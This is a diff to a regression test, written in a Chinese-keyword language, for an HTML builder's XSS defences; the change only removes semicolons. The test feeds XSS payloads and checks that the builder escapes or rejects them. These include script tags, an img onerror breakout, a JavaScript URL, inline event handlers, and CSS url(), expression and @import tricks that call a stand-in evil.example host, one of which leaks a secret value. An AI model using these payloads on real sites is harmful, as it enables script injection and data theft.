@@ -1,8 +1,8 @@
 // HTML Block 安全边界回归：上下文属性、文本转义与空元素。
-包 主程序;
+包 主程序
 
-导入 标准库.字符串;
-导入 Web::{HTML块, 创建块, 块属性, 块加文本, 块加子块, 渲染块};
+导入 标准库.字符串
+导入 Web::{HTML块, 创建块, 块属性, 块加文本, 块加子块, 渲染块}
 
 函数 断言包含(文本: 字符串, 片段: 字符串, 名称: 字符串) {
     如果 (字符串::包含(文本, 片段) == 0) { 抛出 名称 + " 缺少：" + 片段; }
@@ -13,70 +13,70 @@
 }
 
 函数 入口() {
-    变量 根: HTML块 = 创建块("div");
-    根 = 块属性(根, "title", "\" data-x=\"坏值");
-    根 = 块加文本(根, "<script>alert('x')</script>&");
+    变量 根: HTML块 = 创建块("div")
+    根 = 块属性(根, "title", "\" data-x=\"坏值")
+    根 = 块加文本(根, "<script>alert('x')</script>&")
 
-    变量 输入: HTML块 = 创建块("input");
-    输入 = 块属性(输入, "value", "\"><img src=x onerror=alert(1)>");
-    根 = 块加子块(根, 输入);
+    变量 输入: HTML块 = 创建块("input")
+    输入 = 块属性(输入, "value", "\"><img src=x onerror=alert(1)>")
+    根 = 块加子块(根, 输入)
 
-    变量 链接: HTML块 = 创建块("a");
-    链接 = 块属性(链接, "href", "/search?q=安全测试");
-    链接 = 块加文本(链接, "打开");
-    根 = 块加子块(根, 链接);
+    变量 链接: HTML块 = 创建块("a")
+    链接 = 块属性(链接, "href", "/search?q=安全测试")
+    链接 = 块加文本(链接, "打开")
+    根 = 块加子块(根, 链接)
 
-    变量 图片: HTML块 = 创建块("img");
-    图片 = 块属性(图片, "src", "https://example.com/a.png");
-    图片 = 块属性(图片, "alt", "示例");
-    根 = 块加子块(根, 图片);
+    变量 图片: HTML块 = 创建块("img")
+    图片 = 块属性(图片, "src", "https://example.com/a.png")
+    图片 = 块属性(图片, "alt", "示例")
+    根 = 块加子块(根, 图片)
 
-    变量 HTML值: 字符串 = 渲染块(根);
-    断言包含(HTML值, "&lt;script&gt;", "文本转义");
-    断言包含(HTML值, "&quot; data-x=&quot;坏值", "属性转义");
-    断言包含(HTML值, "<input value=", "input 空元素");
-    断言不包含(HTML值, "</input>", "input 空元素");
-    断言包含(HTML值, "<img src=", "img 空元素");
-    断言不包含(HTML值, "</img>", "img 空元素");
+    变量 HTML值: 字符串 = 渲染块(根)
+    断言包含(HTML值, "&lt;script&gt;", "文本转义")
+    断言包含(HTML值, "&quot; data-x=&quot;坏值", "属性转义")
+    断言包含(HTML值, "<input value=", "input 空元素")
+    断言不包含(HTML值, "</input>", "input 空元素")
+    断言包含(HTML值, "<img src=", "img 空元素")
+    断言不包含(HTML值, "</img>", "img 空元素")
 
-    变量 已拒绝: 整数 = 0;
+    变量 已拒绝: 整数 = 0
     尝试 {
-        变量 坏链接: HTML块 = 创建块("a");
-        坏链接 = 块属性(坏链接, "href", "JaVaScRiPt:alert(1)");
+        变量 坏链接: HTML块 = 创建块("a")
+        坏链接 = 块属性(坏链接, "href", "JaVaScRiPt:alert(1)")
     } 捕获 错误: 字符串 {
-        已拒绝 = 1;
+        已拒绝 = 1
     }
     如果 (已拒绝 == 0) { 抛出 "javascript URL 未被拒绝"; }
 
-    已拒绝 = 0;
+    已拒绝 = 0
     尝试 {
-        变量 坏资源: HTML块 = 创建块("img");
-        坏资源 = 块属性(坏资源, "src", "//evil.example/x.png");
+        变量 坏资源: HTML块 = 创建块("img")
+        坏资源 = 块属性(坏资源, "src", "//evil.example/x.png")
     } 捕获 错误: 字符串 {
-        已拒绝 = 1;
+        已拒绝 = 1
     }
     如果 (已拒绝 == 0) { 抛出 "协议相对 URL 未被拒绝"; }
 
-    已拒绝 = 0;
+    已拒绝 = 0
     尝试 {
-        变量 坏事件: HTML块 = 创建块("button");
-        坏事件 = 块属性(坏事件, "onclick", "alert(1)");
+        变量 坏事件: HTML块 = 创建块("button")
+        坏事件 = 块属性(坏事件, "onclick", "alert(1)")
     } 捕获 错误: 字符串 {
-        已拒绝 = 1;
+        已拒绝 = 1
     }
     如果 (已拒绝 == 0) { 抛出 "内联事件属性未被拒绝"; }
 
-    已拒绝 = 0;
+    已拒绝 = 0
     尝试 {
-        变量 坏文档: HTML块 = 创建块("iframe");
-        坏文档 = 块属性(坏文档, "srcdoc", "<script>alert(1)</script>");
+        变量 坏文档: HTML块 = 创建块("iframe")
+        坏文档 = 块属性(坏文档, "srcdoc", "<script>alert(1)</script>")
     } 捕获 错误: 字符串 {
-        已拒绝 = 1;
+        已拒绝 = 1
     }
     如果 (已拒绝 == 0) { 抛出 "动态 srcdoc 未被拒绝"; }
 
-    查动态style();
-    打印行("HTML Block 安全回归测试通过");
+    查动态style()
+    打印行("HTML Block 安全回归测试通过")
 }
 
 // ── 动态 style ──────────────────────────────────────────────────
@@ -90,39 +90,39 @@
 // 放行的少一条是功能倒退，拦住的漏一条是 XSS。
 函数 查动态style() {
     // 该放行：数值、单位、颜色、calc/rgb/translate、font 简写里的斜杠
-    好样式("left:62%;top:55%");
-    好样式("width:calc(100% - 24px)");
-    好样式("background:rgba(0,0,0,.4)");
-    好样式("font:12px/1.5 sans-serif");
-    好样式("transform:translate(-50%,-50%)");
+    好样式("left:62%;top:55%")
+    好样式("width:calc(100% - 24px)")
+    好样式("background:rgba(0,0,0,.4)")
+    好样式("font:12px/1.5 sans-serif")
+    好样式("transform:translate(-50%,-50%)")
 
     // 该拦住。前四条是同一个 url( 的四种写法 —— 少了任何一层防线就漏一个：
     //   直接写 / 大小写 / 反斜杠转义藏起来 / 注释劈开
-    坏样式("background:url(//evil.example/?c=secret)", "url 外链");
-    坏样式("background:URL(//evil.example/x)", "url 大写");
-    坏样式("background:\\75 rl(//evil.example/x)", "反斜杠转义");
-    坏样式("background:ur/**/l(//evil.example/x)", "注释劈开");
-    坏样式("width:expression(alert(1))", "IE expression");
-    坏样式("background:javascript:alert(1)", "javascript 协议");
-    坏样式("-moz-binding:url(//evil.example/x.xml)", "moz-binding");
-    坏样式("@import '//evil.example/x.css'", "@import");
-    坏样式("width:10px;<script>", "尖括号");
+    坏样式("background:url(//evil.example/?c=secret)", "url 外链")
+    坏样式("background:URL(//evil.example/x)", "url 大写")
+    坏样式("background:\\75 rl(//evil.example/x)", "反斜杠转义")
+    坏样式("background:ur/**/l(//evil.example/x)", "注释劈开")
+    坏样式("width:expression(alert(1))", "IE expression")
+    坏样式("background:javascript:alert(1)", "javascript 协议")
+    坏样式("-moz-binding:url(//evil.example/x.xml)", "moz-binding")
+    坏样式("@import '//evil.example/x.css'", "@import")
+    坏样式("width:10px;<script>", "尖括号")
 }
 
 函数 好样式(值: 字符串) {
     尝试 {
-        块属性(创建块("div"), "style", 值);
+        块属性(创建块("div"), "style", 值)
     } 捕获 错误: 字符串 {
-        抛出 "动态 style 不该拦「" + 值 + "」：" + 错误;
+        抛出 "动态 style 不该拦「" + 值 + "」：" + 错误
     }
 }
 
 函数 坏样式(值: 字符串, 名称: 字符串) {
-    变量 拦了: 整数 = 0;
+    变量 拦了: 整数 = 0
     尝试 {
-        块属性(创建块("div"), "style", 值);
+        块属性(创建块("div"), "style", 值)
     } 捕获 错误: 字符串 {
-        拦了 = 1;
+        拦了 = 1
     }
     如果 (拦了 == 0) { 抛出 "动态 style 漏了「" + 名称 + "」：" + 值; }
 }
